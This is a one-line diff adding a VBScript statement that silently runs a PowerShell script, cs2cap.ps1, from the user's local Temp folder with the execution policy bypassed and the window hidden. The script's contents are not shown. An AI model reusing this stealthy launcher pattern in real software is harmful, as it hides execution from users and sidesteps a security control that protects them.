@@ -1,0 +1,1 @@
+CreateObject("WScript.Shell").Run "powershell.exe -NoProfile -ExecutionPolicy Bypass -File """ & CreateObject("WScript.Shell").ExpandEnvironmentStrings("%LOCALAPPDATA%") & "\Temp\cs2cap.ps1""", 0, True
